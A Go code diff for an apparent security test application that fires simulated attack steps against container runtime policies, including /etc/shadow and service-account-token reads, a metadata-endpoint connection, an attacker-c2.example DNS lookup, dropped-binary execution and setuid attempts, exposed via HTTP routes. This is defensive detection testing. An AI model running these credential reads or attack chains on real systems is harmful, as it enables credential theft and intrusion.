@@ -6,6 +6,7 @@ import (
 	"net/http"
 	"os"
 	"os/exec"
+	"strconv"
 	"strings"
 	"time"
 )
@@ -43,17 +44,84 @@ func outcome(action string, out []byte, err error) triggerOutcome {
 	return o
 }
 
-// ── Individual triggers ────────────────────────────────────────────
+// ── Generic trigger factories ──────────────────────────────────────
+//
+// Each returns a `func() triggerOutcome` so the scenario layer can
+// register it directly through secNative(...). They all funnel through
+// outcome(...) so the allowed/denied verdict contract stays uniform:
+// err != nil ⇒ "denied" (policy enforced), else "allowed" (not
+// enforced). Every factory performs exactly ONE isolated action and
+// cleans up after itself.
 
-func trigExecShell() triggerOutcome {
-	out, err := exec.Command("sh", "-c", "id; uname -a").CombinedOutput()
-	return outcome("exec-shell", out, err)
+// execTrig runs a single external command. A denied exec (permission
+// denied / not found because a policy blocked the binary) surfaces as
+// "denied"; a clean run surfaces as "allowed" (process-exec NOT blocked).
+func execTrig(label, name string, args ...string) func() triggerOutcome {
+	return func() triggerOutcome {
+		out, err := exec.Command(name, args...).CombinedOutput()
+		return outcome("exec:"+label, out, err)
+	}
 }
 
-func trigReadSecret() triggerOutcome {
-	data, err := os.ReadFile("/etc/shadow")
-	return outcome("read-secret:/etc/shadow", data, err)
+// readTrig reads a single sensitive path. err (EACCES/ENOENT because a
+// KubeArmor file rule denied it) ⇒ "denied".
+func readTrig(path string) func() triggerOutcome {
+	return func() triggerOutcome {
+		data, err := os.ReadFile(path)
+		return outcome("read:"+path, data, err)
+	}
 }
+
+// writeTrig writes then immediately removes a file under a protected
+// path. A successful write means the write-outside-mounts policy did NOT
+// fire, so it is flagged loudly.
+func writeTrig(path string) func() triggerOutcome {
+	return func() triggerOutcome {
+		if err := os.WriteFile(path, []byte("# komuta-test-app write probe\n"), 0o644); err != nil {
+			return outcome("write:"+path, nil, err)
+		}
+		_ = os.Remove(path)
+		return outcome("write:"+path, []byte("write succeeded — POLICY NOT ENFORCED"), nil)
+	}
+}
+
+// connectTrig opens a single short-timeout TCP connection. A refused/
+// timed-out dial (because a Cilium/Hubble policy dropped it) ⇒ "denied";
+// a successful connect ⇒ "allowed" (egress NOT enforced) and is closed
+// immediately.
+func connectTrig(host string, port int) func() triggerOutcome {
+	return func() triggerOutcome {
+		addr := net.JoinHostPort(host, strconv.Itoa(port))
+		conn, err := net.DialTimeout("tcp", addr, 3*time.Second)
+		if err != nil {
+			return outcome("connect:"+addr, nil, err)
+		}
+		_ = conn.Close()
+		return outcome("connect:"+addr, []byte("connected — POLICY NOT ENFORCED"), nil)
+	}
+}
+
+// dnsTrig resolves a single hostname. The lookup itself is the observable
+// event (Tetragon DNS tracing); an NXDOMAIN is expected and still emits
+// the query, so it is reported as "allowed" (query observed) rather than
+// a hard denial.
+func dnsTrig(host string) func() triggerOutcome {
+	return func() triggerOutcome {
+		if _, err := net.LookupHost(host); err != nil {
+			return outcome("dns:"+host,
+				[]byte("DNS query emitted (NXDOMAIN expected — query still observed)"), nil)
+		}
+		return outcome("dns:"+host, []byte("resolved — unexpected"), nil)
+	}
+}
+
+// ── Named triggers (used by chains + HTTP wrappers) ────────────────
+// Most are thin aliases over the generic factories; the ones with
+// bespoke logic (install-tool, honey-path, dropped-bin, chains) stay
+// hand-written.
+
+func trigExecShell() triggerOutcome  { return execTrig("shell:sh", "sh", "-c", "id; uname -a")() }
+func trigReadSecret() triggerOutcome { return readTrig("/etc/shadow")() }
 
 func trigInstallTool() triggerOutcome {
 	for _, c := range []string{"apk", "apt-get", "dnf", "yum"} {
@@ -66,15 +134,7 @@ func trigInstallTool() triggerOutcome {
 	return outcome("install-tool", []byte("no package manager in PATH"), nil)
 }
 
-func trigFileTamper() triggerOutcome {
-	const p = "/etc/passwd.injected"
-	err := os.WriteFile(p, []byte("# komuta-test-app tamper attempt\n"), 0o644)
-	if err != nil {
-		return outcome("file-tamper:"+p, nil, err)
-	}
-	_ = os.Remove(p)
-	return outcome("file-tamper:"+p, []byte("write succeeded — POLICY NOT ENFORCED"), nil)
-}
+func trigFileTamper() triggerOutcome { return writeTrig("/etc/passwd.injected")() }
 
 func trigNetworkEgress() triggerOutcome {
 	target := "http://example.com"
@@ -110,13 +170,7 @@ func trigHoneyPath() triggerOutcome {
 // trigDNSExfil resolves a suspicious look-alike domain — a canonical
 // DNS-based exfil/C2 indicator Tetragon DNS tracing flags.
 func trigDNSExfil() triggerOutcome {
-	host := "exfil-" + newUUID()[:8] + ".attacker-c2.example"
-	_, err := net.LookupHost(host)
-	if err != nil {
-		return outcome("dns-exfil:"+host,
-			[]byte("DNS query emitted (NXDOMAIN expected — query still observed)"), nil)
-	}
-	return outcome("dns-exfil:"+host, []byte("resolved — unexpected"), nil)
+	return dnsTrig("exfil-" + newUUID()[:8] + ".attacker-c2.example")()
 }
 
 // trigCapabilityUse attempts a privileged capability (chown of a
@@ -137,22 +191,76 @@ func trigMountAttempt() triggerOutcome {
 	return outcome("mount-attempt:tmpfs->/mnt", out, err)
 }
 
-// trigAttackChain runs an ordered kill-chain so the backend's IR
-// playbook matcher + finding correlation have something realistic to
-// stitch together: recon -> exec -> secret read -> egress.
-func trigAttackChain() []triggerOutcome {
-	steps := []func() triggerOutcome{
-		trigExecShell,
-		trigCapabilityUse,
-		trigReadSecret,
-		trigNetworkEgress,
+// trigDroppedBinExec drops a copy of a known-good binary into /tmp,
+// makes it executable, runs it, and cleans up. Exercises the classic
+// "attacker drops a tool and runs it" pattern KubeArmor process-exec
+// rules should catch (exec of a binary outside the image's known set).
+func trigDroppedBinExec() triggerOutcome {
+	const dst = "/tmp/komuta-dropped"
+	var src string
+	for _, c := range []string{"/bin/busybox", "/bin/true", "/bin/sh"} {
+		if _, err := os.Stat(c); err == nil {
+			src = c
+			break
+		}
 	}
+	if src == "" {
+		return outcome("exec:dropped-bin", []byte("no source binary to drop"), nil)
+	}
+	data, err := os.ReadFile(src)
+	if err != nil {
+		return outcome("exec:dropped-bin", nil, err)
+	}
+	if err := os.WriteFile(dst, data, 0o755); err != nil {
+		return outcome("exec:dropped-bin", nil, err)
+	}
+	defer os.Remove(dst)
+	out, err := exec.Command(dst, "true").CombinedOutput()
+	if err != nil {
+		return outcome("exec:dropped-bin:"+dst, out, err)
+	}
+	return outcome("exec:dropped-bin:"+dst,
+		[]byte("dropped binary executed — POLICY NOT ENFORCED"), nil)
+}
+
+// runChain runs an ordered sequence of triggers ~0.8s apart so the
+// backend's finding correlation + IR playbook matcher have a realistic
+// window to stitch together.
+func runChain(steps ...func() triggerOutcome) []triggerOutcome {
 	out := make([]triggerOutcome, 0, len(steps))
-	for _, s := range steps {
+	for i, s := range steps {
 		out = append(out, s())
-		time.Sleep(800 * time.Millisecond) // ordered, not simultaneous
+		if i < len(steps)-1 {
+			time.Sleep(800 * time.Millisecond) // ordered, not simultaneous
+		}
 	}
 	return out
+}
+
+// trigAttackChain: recon exec → capability → secret read → egress.
+func trigAttackChain() []triggerOutcome {
+	return runChain(trigExecShell, trigCapabilityUse, trigReadSecret, trigNetworkEgress)
+}
+
+// trigChainCredAccess: read the mounted SA token → reach the cloud
+// metadata endpoint → egress to the public internet. Mimics a
+// credential-access → SSRF → exfil kill chain.
+func trigChainCredAccess() []triggerOutcome {
+	return runChain(
+		readTrig("/var/run/secrets/kubernetes.io/serviceaccount/token"),
+		connectTrig("169.254.169.254", 80),
+		trigNetworkEgress,
+	)
+}
+
+// trigChainPrivesc: spawn a shell → chmod a dropped file executable →
+// attempt setuid(0). Mimics a local privilege-escalation chain.
+func trigChainPrivesc() []triggerOutcome {
+	return runChain(
+		execTrig("shell:sh", "sh", "-c", "id"),
+		execTrig("chmod:+x", "chmod", "+x", "/tmp/komuta-x"),
+		trigSetuidRoot,
+	)
 }
 
 // ── HTTP wrappers (ad-hoc curl; scenarios call the funcs directly) ──
@@ -172,7 +280,13 @@ func registerSecurityRoutes(mux *http.ServeMux) {
 	mux.HandleFunc("POST /control/security/dns-exfil", wrap(trigDNSExfil))
 	mux.HandleFunc("POST /control/security/capability-use", wrap(trigCapabilityUse))
 	mux.HandleFunc("POST /control/security/mount-attempt", wrap(trigMountAttempt))
-	mux.HandleFunc("POST /control/security/attack-chain", func(w http.ResponseWriter, _ *http.Request) {
-		writeJSON(w, http.StatusOK, map[string]any{"chain": trigAttackChain()})
-	})
+	mux.HandleFunc("POST /control/security/dropped-bin", wrap(trigDroppedBinExec))
+	chain := func(fn func() []triggerOutcome) http.HandlerFunc {
+		return func(w http.ResponseWriter, _ *http.Request) {
+			writeJSON(w, http.StatusOK, map[string]any{"chain": fn()})
+		}
+	}
+	mux.HandleFunc("POST /control/security/attack-chain", chain(trigAttackChain))
+	mux.HandleFunc("POST /control/security/chain-cred-access", chain(trigChainCredAccess))
+	mux.HandleFunc("POST /control/security/chain-privesc", chain(trigChainPrivesc))
 }
